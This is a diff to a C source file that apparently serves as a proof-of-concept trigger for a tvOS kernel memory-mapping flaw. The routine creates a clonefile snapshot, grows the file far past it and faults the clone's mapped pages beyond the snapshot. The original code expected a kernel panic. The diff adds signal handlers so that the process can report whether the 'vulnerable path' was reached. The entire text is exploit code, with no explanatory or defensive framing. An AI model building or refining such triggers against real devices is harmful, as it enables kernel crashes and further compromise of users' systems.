@@ -14,12 +14,20 @@
 #include <unistd.h>
 #include <fcntl.h>
 #include <errno.h>
+#include <signal.h>
 #include <sys/stat.h>
 #include <sys/mman.h>
 #include <sys/clonefile.h>
 
 #define SNAP_SZ   0x10000     /* size captured in the clonefile snapshot   */
 #define GROW_SZ   0x400000    /* grown far past the snapshot (32 MB)       */
+
+static volatile sig_atomic_t g_vmo_faulted = 0;
+
+static void vmo_sig_handler(int signo) {
+    (void)signo;
+    g_vmo_faulted = 1;
+}
 
 int trigger_vmo_snapshot(int mode) {
     (void)mode;
@@ -65,7 +73,15 @@ int trigger_vmo_snapshot(int mode) {
     }
     close(fd);
 
-    /* 4. fault the CLONE beyond snapshotted size */
+    /* 4. fault the CLONE beyond snapshotted size (catch SIGBUS/SIGSEGV) */
+    struct sigaction sa, old;
+    memset(&sa, 0, sizeof(sa));
+    sa.sa_handler = vmo_sig_handler;
+    sigemptyset(&sa.sa_mask);
+    sa.sa_flags = 0;
+    sigaction(SIGBUS, &sa, &old);
+    sigaction(SIGSEGV, &sa, &old);
+
     int c = open(dst, O_RDONLY);
     if (c < 0) { tvos_logf("[vmo] open dst: %s", strerror(errno)); return -1; }
     if (fstat(c, &st) == 0)
@@ -76,14 +92,22 @@ int trigger_vmo_snapshot(int mode) {
 
     volatile char sink = 0;
     long nfault = 0;
-    for (off_t o = SNAP_SZ; o < GROW_SZ; o += 0x1000) {
+    for (off_t o = SNAP_SZ; o < GROW_SZ && !g_vmo_faulted; o += 0x1000) {
         sink += m[o];
         nfault++;
         if ((nfault & 0x3ff) == 0)
             tvos_logf("[vmo] faulting past snapshot: %ld pages (sink=%d)", nfault, (int)sink);
     }
+
+    sigaction(SIGBUS, &old, NULL);
+    sigaction(SIGSEGV, &old, NULL);
+
     munmap(m, GROW_SZ);
-    tvos_logf("[vmo] faulted %ld pages past snapshot (sink=%d) - watch for panic", nfault, (int)sink);
+    if (g_vmo_faulted) {
+        tvos_logf("[vmo] fault past snapshot after %ld pages (sink=%d) - vulnerable path reached", nfault, (int)sink);
+    } else {
+        tvos_logf("[vmo] faulted %ld pages past snapshot (sink=%d) - no fault observed", nfault, (int)sink);
+    }
     unlink(src); unlink(dst);
     return -1;
 }
